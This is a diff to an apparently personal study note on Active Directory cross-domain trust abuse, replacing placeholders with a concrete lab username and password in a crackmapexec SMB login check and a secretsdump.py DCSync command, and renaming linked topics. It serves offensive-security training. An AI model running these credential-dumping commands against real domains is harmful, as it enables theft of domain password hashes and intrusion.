@@ -112,10 +112,10 @@ Get-DomainForeignUser -Domain <Target_Domain>
 Once you have valid credentials or a forged token for the target domain:
 ```bash
 # Verify access to the target domain
-crackmapexec smb <TARGET_DOMAIN_DC_IP> -u <user> -p '<password>' -d <TARGET_DOMAIN>
+crackmapexec smb <TARGET_DOMAIN_DC_IP> -u forend -p 'Klmcargo2' -d <TARGET_DOMAIN>
 
 # Perform DCSync from the trusted domain against the target domain
-secretsdump.py <TARGET_DOMAIN>/<user>:<password>@<TARGET_DOMAIN_DC_IP>
+secretsdump.py <TARGET_DOMAIN>/forend:Klmcargo2@<TARGET_DOMAIN_DC_IP>
 ```
 
 ---
@@ -153,10 +153,10 @@ Check for SID Filtering / Foreign Groups / Password Reuse -> Pivot to Target Dom
 
 ## 🔗 Related Topics
 
-- [[Kerberoasting & ASREPRoasting]]
-- [[Active Directory SID History Abuse]]
-- [[Mimikatz & Token Manipulation]]
-- [[BloodHound Querying]]
+- [[🍖 11_Kerberoasting]] · [[🍖 10_ASREP_Roasting]]
+- [[🌲 _Xross_Forest_Abuse]]
+- [[🪟 06_Windows_Credentials]]
+- [[🩸 12_BloodHound]]
 
 ---
 
@@ -166,4 +166,3 @@ Check for SID Filtering / Foreign Groups / Password Reuse -> Pivot to Target Dom
 - [ ] HTB Machine: Forest / Active (Practice cross-domain enumeration)
 - [ ] Map a multi-domain lab environment using `Get-DomainTrustMapping`
 - [ ] Practice identifying Foreign Group Members in PowerView
-```
